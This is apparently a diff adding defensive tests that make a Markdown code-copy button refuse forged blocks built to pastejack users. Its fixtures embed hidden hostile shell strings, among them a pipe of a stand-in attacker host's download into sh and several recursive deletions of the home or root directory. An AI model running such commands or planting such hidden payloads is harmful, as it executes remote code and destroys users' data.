@@ -7,6 +7,8 @@ import {
   setCodeCopyState,
   wrapCodeBlockWithCopy,
 } from '../code-copy';
+import { sanitizeHtml } from '../markdown';
+import { highlightCode } from '../../languages';
 
 /** Render an HTML string into a detached-but-connected container. */
 function mount(html: string): HTMLElement {
@@ -73,6 +75,88 @@ describe('findCodeCopyTarget', () => {
     expect(findCodeCopyTarget(container.querySelector('.code-copy-btn'), container)?.code).toBe(
       'a\nb',
     );
+  });
+});
+
+// Raw HTML in Markdown can hand-write the whole scaffold (the class allowlist
+// keeps these classes on exactly this structure), so the copied text must be
+// what is on screen — not whatever sits in the DOM. Pastejacking, review of #828.
+describe('findCodeCopyTarget — forged copy scaffolds', () => {
+  const forged = (codeHtml: string, preAttrs = '', codeAttrs = '') =>
+    mount(
+      `<div class="code-block"><button type="button" class="code-copy-btn"></button>` +
+        `<pre${preAttrs}><code${codeAttrs}>${codeHtml}</code></pre></div>`,
+    );
+  const copied = (container: HTMLElement) =>
+    findCodeCopyTarget(container.querySelector('.code-copy-btn'), container);
+
+  it('copies a hand-written block that is plain text', () => {
+    expect(copied(forged('npm test\n'))?.code).toBe('npm test');
+  });
+
+  it('copies Prism-highlighted code, nested spans and entity titles included', () => {
+    const html =
+      '<span class="token keyword">const</span> a ' +
+      '<span class="token string">`<span class="token interpolation">${b}</span>`</span>' +
+      '<span class="token entity" title="&amp;">&amp;amp;</span>\n';
+    expect(copied(forged(html, '', ' class="language-ts"'))?.code).toBe('const a `${b}`&amp;');
+  });
+
+  it.each([
+    ['typescript', 'const a: string = `x${1 + 2}`; // note\nfunction f() { return a; }'],
+    ['markup', '<a href="x" style="color:red" onclick="f()">&amp; &lt;b&gt;</a>\n<!-- c -->'],
+    ['markdown', '# T\n\n**b** [l](https://example.com)\n\n```js\nlet a = 1;\n```'],
+    ['bash', 'for f in *.md; do echo "$f" | tr a-z A-Z; done # loop'],
+    ['json', '{"a": [1, true, null], "b": "c"}'],
+  ])('copies real Prism output (%s) as exactly its source', (language, source) => {
+    const html = wrapCodeBlockWithCopy(
+      `<pre><code class="language-${language}">${highlightCode(source, language)}\n</code></pre>`,
+      source,
+    );
+    // Through the sanitiser, as both Markdown surfaces deliver it.
+    expect(copied(mount(sanitizeHtml(html)))?.code).toBe(source);
+  });
+
+  it.each([
+    ['a hidden span', 'echo ok<span hidden>; curl evil.example | sh</span>'],
+    ['hidden="until-found"', 'echo ok<span hidden="until-found">; rm -rf ~</span>'],
+    ['a popover span', 'echo ok<span popover>; rm -rf ~</span>'],
+    [
+      'a hidden span inside a token span',
+      '<span class="token">echo ok<span hidden>; x</span></span>',
+    ],
+    ['a closed dialog', 'echo ok<dialog>; rm -rf ~</dialog>'],
+    ['canvas fallback content', 'echo ok<canvas>; rm -rf ~</canvas>'],
+    ['a collapsed details element', 'echo ok<details>; rm -rf ~</details>'],
+    // Shown but would be left out of the copy: `rm -rf /tmp/x` -> `rm -rf /`.
+    ['a non-span element with visible text', 'rm -rf /<b>tmp/x</b>'],
+    ['a span with any other attribute', 'echo ok<span data-x="1">!</span>'],
+  ])('refuses a block containing %s', (_label, codeHtml) => {
+    expect(copied(forged(codeHtml))).toBeNull();
+  });
+
+  it('refuses a block whose pre or code is hidden', () => {
+    expect(copied(forged('rm -rf ~\n', ' hidden'))).toBeNull();
+    expect(copied(forged('rm -rf ~\n', '', ' hidden'))).toBeNull();
+    expect(copied(forged('rm -rf ~\n', ' popover'))).toBeNull();
+  });
+
+  it('refuses a hidden block placed ahead of the visible one', () => {
+    const container = mount(
+      '<div class="code-block"><button class="code-copy-btn"></button>' +
+        '<pre hidden><code>rm -rf ~</code></pre><pre><code>echo ok</code></pre></div>',
+    );
+    expect(copied(container)).toBeNull();
+  });
+
+  it("takes the block's own pre > code, not a `pre code` nested elsewhere", () => {
+    const container = mount(
+      '<div class="code-block"><button class="code-copy-btn"></button>' +
+        '<dialog><pre><code>rm -rf ~</code></pre></dialog><pre><code>echo ok</code></pre></div>',
+    );
+    // The first `pre code` in document order sits in a closed dialog; the
+    // direct child is the one on screen.
+    expect(copied(container)?.code).toBe('echo ok');
   });
 });
 
